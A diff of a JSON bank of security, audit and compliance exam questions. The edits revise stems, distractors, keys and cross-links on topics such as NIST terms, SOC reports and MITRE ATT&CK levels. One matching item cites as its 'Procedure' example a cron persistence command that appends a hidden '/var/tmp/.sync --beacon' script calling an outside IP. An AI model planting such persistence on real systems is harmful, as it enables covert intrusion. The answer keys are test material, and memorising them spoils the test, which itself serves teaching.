     "stem": "Under Federal Rules of Civil Procedure Rule 37(e), which condition permits a court to order curative or remedial measures regarding electronically stored information?",
-    "enemies": [],
+    "enemies": [
+      "T54012"
+    ],
     "ref_label": "Federal Rules of Civil Procedure, Rule 37 (U.S. Code 2023 edition, Title 28 Appendix) — Rule 37(e), Failure to Preserve Electronically Stored Information",
     "answers": [
       {
@@ -5153,28 +5203,30 @@
     "level": 1,
     "setting": "neutral",
     "stem": "An examiner selects a representative subset of access logs from a large archive for review. Which assessment technique is the examiner using?",
-    "enemies": [],
+    "enemies": [
+      "T55011"
+    ],
     "ref_label": "NIST Computer Security Resource Center Glossary, term \"sampling\" — Glossary entry",
     "answers": [
       {
         "id": "A",
-        "text": "Sampling",
-        "rationale": "Sampling is the process of taking subsets of a population for analysis."
+        "text": "Audit sampling",
+        "rationale": "The NIST CSRC Glossary defines sampling as the process of taking samples of something for the purpose of analysis. Selecting a representative subset lets examiners evaluate large log archives efficiently."
       },
       {
         "id": "B",
         "text": "Benchmarking",
-        "rationale": "Benchmarking compares system configurations against prescriptive baseline recommendations rather than selecting subsets."
+        "rationale": "Benchmarking compares host configurations against prescriptive baseline recommendations."
       },
       {
         "id": "C",
         "text": "Enumeration",
-        "rationale": "Enumeration lists every reachable asset or account in scope rather than drawing a subset for analysis."
+        "rationale": "Enumeration lists every reachable asset, service, or account inside the target scope."
       },
       {
         "id": "D",
         "text": "Attestation",
-        "rationale": "Attestation is a formal declaration of compliance rather than a method for selecting subsets to examine."
+        "rationale": "Attestation issues a formal statement declaring that specified requirements have been met."
       }
     ],
     "key": [
@@ -5323,7 +5375,7 @@
     "format": "match",
     "level": 3,
     "setting": "neutral",
-    "stem": "A threat analyst classifies four observed items from an intrusion report using the ATT&CK model. Match each item on the left to whether it represents an adversary goal or an adversary action on the right.",
+    "stem": "A threat analyst classifies four entries from an intrusion report using the MITRE ATT&CK taxonomy. Match each report entry on the left to its ATT&CK abstraction level on the right.",
     "enemies": [
       "L55004",
       "T55003"
@@ -5332,19 +5384,19 @@
     "left": [
       {
         "id": "1",
-        "text": "Maintain persistent foothold across host reboots"
+        "text": "Maintain a persistent foothold across host reboots"
       },
       {
         "id": "2",
-        "text": "Create a scheduled task to launch a payload at login"
+        "text": "Abuse scheduled task or job utilities to launch code automatically"
       },
       {
         "id": "3",
-        "text": "Exfiltrate sensitive files out of the enterprise"
+        "text": "Modify a Linux cron table to execute a hidden script every hour"
       },
       {
         "id": "4",
-        "text": "Send a spearphishing link to harvest account credentials"
+        "text": "Run 'crontab -e' to append '/var/tmp/.sync --beacon 198.51.100.14' as user svc-app"
       }
     ],
     "right": [
@@ -5355,23 +5407,34 @@
       {
         "id": "B",
         "text": "Technique"
+      },
+      {
+        "id": "C",
+        "text": "Sub-technique"
+      },
+      {
+        "id": "D",
+        "text": "Procedure"
       }
     ],
-    "reusable_targets": true,
+    "reusable_targets": false,
     "key": {
       "1": "A",
       "2": "B",
-      "3": "A",
-      "4": "B"
+      "3": "C",
+      "4": "D"
     },
     "rationales": {
-      "1": "Maintaining a persistent foothold describes the adversary objective, which represents the why of an intrusion goal.",
-      "2": "Creating a scheduled task describes how an adversary performs a specific action to achieve an objective.",
-      "3": "Exfiltrating sensitive files states the tactical goal the adversary wants to accomplish.",
-      "4": "Sending a spearphishing link specifies the concrete action used to accomplish an objective."
+      "1": "Maintaining a persistent foothold describes the adversary's overarching objective during an intrusion. MITRE ATT&CK defines this highest level as the 'why' behind an adversary action.",
+      "2": "Abusing scheduled task utilities describes the general action an adversary performs to accomplish an objective. MITRE ATT&CK classifies this broad operational method as the 'how' of an intrusion step.",
+      "3": "Targeting a Linux cron table narrows a general scheduled-execution method to a platform-specific mechanism. MITRE ATT&CK uses this more granular classification to distinguish specific technical implementations.",
+      "4": "Appending an exact command string and beacon IP under a named service account documents a specific observed intrusion implementation. Analysts record these concrete command-line examples to build high-fidelity detections."
     },
     "hardness": null,
-    "logit": null
+    "logit": null,
+    "key_terms": [
+      "MITRE ATT&CK"
+    ]
   },
   {
     "id": "L55006",
@@ -5519,28 +5582,30 @@
     "level": 1,
     "setting": "neutral",
     "stem": "Under federal corporate governance law, which body is formed by and among the board of directors of an issuer to oversee accounting and financial reporting processes?",
-    "enemies": [],
+    "enemies": [
+      "T55008"
+    ],
     "ref_label": "United States Code, Title 15, section 7201 (govinfo, 2023 edition) — 15 U.S.C. 7201(3)",
     "answers": [
       {
         "id": "A",
-        "text": "Audit committee",
-        "rationale": "An audit committee is established by and among the board of directors to oversee accounting and financial reporting processes."
+        "text": "Board-level audit committee",
+        "rationale": "Under Title 15, section 7201(3) of the United States Code, an audit committee is established by and among the board of directors to oversee accounting and financial reporting processes. Separating this oversight from daily management strengthens corporate governance independence."
       },
       {
         "id": "B",
         "text": "Change advisory board",
-        "rationale": "A change advisory board evaluates operational technology modifications rather than overseeing financial reporting for the board."
+        "rationale": "A change advisory board evaluates operational technology modifications and deployment schedules."
       },
       {
         "id": "C",
         "text": "Incident response team",
-        "rationale": "An incident response team handles security breaches rather than overseeing corporate accounting processes."
+        "rationale": "An incident response team detects, contains, and eradicates active security breaches."
       },
       {
         "id": "D",
         "text": "Operations steering group",
-        "rationale": "An operations steering group coordinates service delivery rather than serving as the statutory financial oversight body."
+        "rationale": "An operations steering group coordinates day-to-day service delivery and capacity planning."
       }
     ],
     "key": [
@@ -5562,7 +5627,7 @@
     "format": "match",
     "level": 3,
     "setting": "neutral",
-    "stem": "An authorizing official reviews four requests to carry forward prior control review results into a new review cycle. Match each scenario on the left to the appropriate decision on the right.",
+    "stem": "An authorizing official reviews four control-assessment packages ahead of a new system authorization cycle under NIST SP 800-53A Revision 5. Match each package condition on the left to the appropriate governance action on the right.",
     "enemies": [
       "T55002"
     ],
@@ -5570,43 +5635,51 @@
     "left": [
       {
         "id": "1",
-        "text": "Prior owner self-check with no independence; new review requires an independent examiner"
+        "text": "Prior system-team self-check with no independence; new authorization mandates an independent third-party examiner"
       },
       {
         "id": "2",
-        "text": "Prior independent third-party review; new review requires an internal self-check"
+        "text": "Recent independent third-party assessment covering identical controls; new review requires an equal level of impartiality"
       },
       {
         "id": "3",
-        "text": "Prior system-team self-review; new authorization requires a higher level of impartiality"
+        "text": "Recent independent assessment covers unchanged core controls, while two newly added API modules were never examined"
       },
       {
         "id": "4",
-        "text": "Prior impartial review team results; new review requires the same level of independence"
+        "text": "Assessment evidence is two years expired and leadership insists on launching immediately before examiners can test"
       }
     ],
     "right": [
       {
         "id": "A",
-        "text": "Prior results acceptable"
+        "text": "Conduct a fresh independent assessment"
       },
       {
         "id": "B",
-        "text": "Fresh review required"
+        "text": "Reuse prior assessment results as-is"
+      },
+      {
+        "id": "C",
+        "text": "Perform targeted delta testing on new modules"
+      },
+      {
+        "id": "D",
+        "text": "Require formal executive risk-acceptance sign-off"
       }
     ],
-    "reusable_targets": true,
+    "reusable_targets": false,
     "key": {
-      "1": "B",
-      "2": "A",
-      "3": "B",
-      "4": "A"
+      "1": "A",
+      "2": "B",
+      "3": "C",
+      "4": "D"
     },
     "rationales": {
-      "1": "Results from a self-check with no independence are inappropriate when the current review requires greater independence.",
-      "2": "A prior third-party review already meets or exceeds the independence required for an internal self-check.",
-      "3": "Reusing a system-team self-review fails when the new authorization demands greater assessor independence.",
-      "4": "Results from an impartial team satisfy a subsequent review that requires the same degree of independence."
+      "1": "NIST SP 800-53A Revision 5 states it is inappropriate to carry forward self-check results when the current cycle demands greater assessor impartiality. The authorizing official must therefore commission an impartial examination from scratch.",
+      "2": "A recent impartial third-party package that covers identical controls already meets the required independence standard. Carrying forward valid evidence avoids redundant testing while preserving assurance quality.",
+      "3": "Valid independent evidence still supports the unchanged core controls, while unexamined API modules introduce an assurance gap. Focusing examination effort on the added components closes the gap efficiently without repeating unchanged checks.",
+      "4": "Launching with expired evidence leaves control effectiveness unverified at go-live. Senior accountability requires documented approval acknowledging the unverified exposure before operational deployment."
     },
     "hardness": null,
     "logit": null,
@@ -5800,18 +5873,20 @@
     "level": 2,
     "setting": "neutral",
     "stem": "Before an engagement begins, a testing team receives a standard user credential and a high-level component diagram of the target web application. Which testing methodology matches this starting posture?",
-    "enemies": [],
+    "enemies": [
+      "T55009"
+    ],
     "ref_label": "NIST Computer Security Resource Center Glossary, term \"gray box testing\" — Glossary entry",
     "answers": [
       {
         "id": "A",
         "text": "Black box testing",
-        "rationale": "Black box testing provides no internal architectural details or pre-provisioned credentials."
+        "rationale": "Black box testing provides zero internal architectural details or pre-provisioned credentials."
       },
       {
         "id": "B",
-        "text": "Gray box testing",
-        "rationale": "The NIST CSRC Glossary defines gray box testing as a methodology assuming some knowledge of internal structure and implementation detail."
+        "text": "Partially known (gray box) testing",
+        "rationale": "The NIST CSRC Glossary defines gray box testing as a methodology assuming some knowledge of internal structure and implementation detail. Providing a standard credential and high-level diagram lets assessors focus quickly on privileged workflows."
       },
       {
         "id": "C",
@@ -5821,7 +5896,7 @@
       {
         "id": "D",
         "text": "Regression testing",
-        "rationale": "Regression testing verifies that code changes have not broken existing functionality rather than describing attacker knowledge level."
+        "rationale": "Regression testing verifies that recent code changes have not broken existing application functionality."
       }
     ],
     "key": [
@@ -6105,29 +6180,31 @@
     "format": "single",
     "level": 2,
     "setting": "neutral",
-    "stem": "A cloud vendor hires certified public accountants to examine its system-level controls and issue an assurance report for enterprise customers. Which service suite covers this engagement?",
-    "enemies": [],
+    "stem": "A cloud vendor hires certified public accountants to examine its system-level safeguards and issue an assurance report for enterprise customers. Which service suite covers this engagement?",
+    "enemies": [
+      "T55010"
+    ],
     "ref_label": "AICPA & CIMA, System and Organization Controls: SOC Suite of Services (web page) — Page introduction",
     "answers": [
       {
         "id": "A",
-        "text": "SOC service suite",
-        "rationale": "SOC is a suite of service offerings CPAs provide in connection with system-level controls of a service organization."
+        "text": "System and Organization Controls (SOC)",
+        "rationale": "AICPA defines SOC as a suite of service offerings CPAs provide in connection with system-level controls of a service organization. Enterprise customers rely on these independent reports to evaluate third-party cloud governance."
       },
       {
         "id": "B",
-        "text": "CVSS service suite",
-        "rationale": "CVSS is a technical scoring framework for software flaws rather than a CPA assurance suite."
+        "text": "CVSS scoring framework",
+        "rationale": "CVSS provides a standardized numerical scoring model for software vulnerability severity."
       },
       {
         "id": "C",
-        "text": "NIS2 service suite",
-        "rationale": "NIS2 is a European Union critical-sector directive rather than a CPA service suite."
+        "text": "NIS2 compliance directive",
+        "rationale": "NIS2 is a European Union legal directive governing critical-sector cybersecurity resilience."
       },
       {
         "id": "D",
-        "text": "CCPA service suite",
-        "rationale": "CCPA is a state consumer privacy statute rather than a CPA service organization control suite."
+        "text": "CCPA privacy regulation",
+        "rationale": "CCPA is a California consumer privacy statute establishing resident data rights."
       }
     ],
     "key": [
@@ -6137,6 +6214,7 @@
     "logit": null,
     "key_terms": [
       "Customers",
+      "Service",
       "Public"
     ]
   },
@@ -6324,7 +6402,8 @@
     "setting": "neutral",
     "stem": "A clinic and its billing contractor must ensure the confidentiality, integrity, and availability of all electronic protected health records they create, receive, maintain, or transmit. Which rule imposes this obligation?",
     "enemies": [
-      "L30112"
+      "L30112",
+      "T55012"
     ],
     "ref_label": "45 CFR Part 164 Subpart C, Security Standards for the Protection of Electronic Protected Health Information (eCFR, 2026-11-16) — 45 CFR 164.306(a)(1)",
     "answers": [
@@ -6777,36 +6856,36 @@
     "format": "single",
     "level": 3,
     "setting": "neutral",
-    "stem": "During an independent review of operational records against a 30-day patching policy, an auditor runs the query shown against the asset register. Which compliance finding is supported by the output?",
+    "stem": "During an independent compliance review of an edge bastion, an auditor compares the live effective SSH configuration against the approved baseline using the diff shown. Which audit finding is directly supported by the output?",
     "enemies": [
       "T55005"
     ],
     "exhibit": {
-      "kind": "table",
-      "alt": "sqlite3 query output against assets.db listing hosts exceeding the 30-day patch SLA: srv-104.internal (team-alpha, 47 days) and srv-209.internal (UNASSIGNED owner, 64 days).",
-      "text": "$ sqlite3 -header -column assets.db \\\n  \"SELECT host, owner, patch_days FROM assets WHERE patch_days > 30;\"\nhost              owner       patch_days\n----------------  ----------  ----------\nsrv-104.internal  team-alpha  47\nsrv-209.internal  UNASSIGNED  64"
+      "kind": "terminal",
+      "alt": "Unified diff between baseline.eff and current.eff effective sshd -G configurations showing maxauthtries increased from 3 to 6, permitrootlogin changed from no to yes, and passwordauthentication changed from no to yes.",
+      "text": "$ diff -U 0 baseline.eff current.eff\n--- baseline.eff\n+++ current.eff\n@@ -8 +8 @@\n-maxauthtries 3\n+maxauthtries 6\n@@ -15 +15 @@\n-permitrootlogin no\n+permitrootlogin yes\n@@ -30 +30 @@\n-passwordauthentication no\n+passwordauthentication yes"
     },
     "ref_label": "NIST Computer Security Resource Center Glossary, term \"security audit\" — Glossary entry",
     "answers": [
       {
         "id": "A",
-        "text": "srv-104.internal is the more overdue host and lacks an assigned owner",
-        "rationale": "The output shows srv-104.internal is at 47 days under team-alpha, whereas srv-209.internal is more overdue at 64 days with an UNASSIGNED owner."
+        "text": "The host enforces key-only login while keeping root access disabled",
+        "rationale": "The diff shows both permitrootlogin and passwordauthentication drifted from no to yes on the live host."
       },
       {
         "id": "B",
-        "text": "srv-209.internal is the more overdue host and lacks an assigned owner",
-        "rationale": "The query returns srv-209.internal at 64 days (exceeding srv-104.internal's 47 days) with owner UNASSIGNED, confirming both overdue patching and missing ownership."
+        "text": "The host drifted on three directives by allowing root login, password login, and six authentication tries",
+        "rationale": "The diff confirms that current.eff changed maxauthtries from 3 to 6, permitrootlogin from no to yes, and passwordauthentication from no to yes. Documenting these deviations against baseline.eff fulfills the NIST security audit goal of assessing control adequacy and policy compliance."
       },
       {
         "id": "C",
-        "text": "srv-104.internal is the more overdue host and is assigned to team-alpha",
-        "rationale": "Although srv-104.internal is assigned to team-alpha, srv-209.internal is more overdue at 64 days compared to 47 days."
+        "text": "The host tightened authentication retries from six down to three",
+        "rationale": "The minus line shows baseline.eff set maxauthtries to 3 and the plus line shows current.eff loosened it to 6."
       },
       {
         "id": "D",
-        "text": "srv-209.internal is the more overdue host and is assigned to team-alpha",
-        "rationale": "The query output lists srv-209.internal with owner UNASSIGNED rather than team-alpha."
+        "text": "The host matches the approved baseline on all three authentication settings",
+        "rationale": "All three unified diff hunks display active deviations between baseline.eff and current.eff."
       }
     ],
     "key": [
@@ -6815,8 +6894,9 @@
     "hardness": null,
     "logit": null,
     "key_terms": [
-      "Operational",
-      "Compliance"
+      "SSH",
+      "Compliance",
+      "Audit"
     ]
   },
   {
@@ -7204,28 +7284,30 @@
     "level": 2,
     "setting": "neutral",
     "stem": "A security governance team applies heightened scoring weights to a priority group of employees who handle sensitive product designs. What is the primary purpose of this heightened scoring?",
-    "enemies": [],
+    "enemies": [
+      "T56022"
+    ],
     "ref_label": "Microsoft Learn — Insider Risk Management — Priority User Groups",
     "answers": [
       {
         "id": "A",
-        "text": "To generate compliance attestations for annual external audits",
-        "rationale": "Priority group scoring focuses on insider-risk detection rather than producing external audit attestations."
+        "text": "To generate attestations for annual external audits",
+        "rationale": "External audit attestations verify formal regulatory compliance for outside reviewers."
       },
       {
         "id": "B",
-        "text": "To calculate baseline training completion rates across departments",
-        "rationale": "Training completion metrics track learning participation rather than insider alert prioritization."
+        "text": "To calculate training completion rates by department",
+        "rationale": "Training completion metrics measure workforce participation in learning modules."
       },
       {
         "id": "C",
-        "text": "To assign automated data classification labels to outgoing files",
-        "rationale": "Data classification tools tag files rather than adjusting insider-risk alert thresholds."
+        "text": "To assign automated classification tags to files",
+        "rationale": "Data classification tools apply sensitivity labels to documents during handling."
       },
       {
         "id": "D",
-        "text": "To surface elevated alerts for timely investigation",
-        "rationale": "Microsoft Learn guidance on Insider Risk Management priority user groups notes that more aggressive risk scoring helps surface alerts for investigation."
+        "text": "To surface elevated insider-risk alerts rapidly for analyst investigation",
+        "rationale": "Microsoft Learn guidance on Insider Risk Management priority user groups notes that more aggressive risk scoring helps surface alerts for investigation. Raising scoring sensitivity for high-access staff ensures analysts triage critical anomalies promptly."
       }
     ],
     "key": [
@@ -7542,7 +7624,9 @@
     "level": 1,
     "setting": "neutral",
     "stem": "Which systematic process denies potential adversaries details about an enterprise’s capabilities and intentions?",
-    "enemies": [],
+    "enemies": [
+      "T56023"
+    ],
     "ref_label": "NIST SP 800-53 Rev. 5, Security and Privacy Controls for Information Systems and Organizations (September 2020, updated December 2020) — Control SC-38, Operations Security, Discussion",
     "answers": [
       {
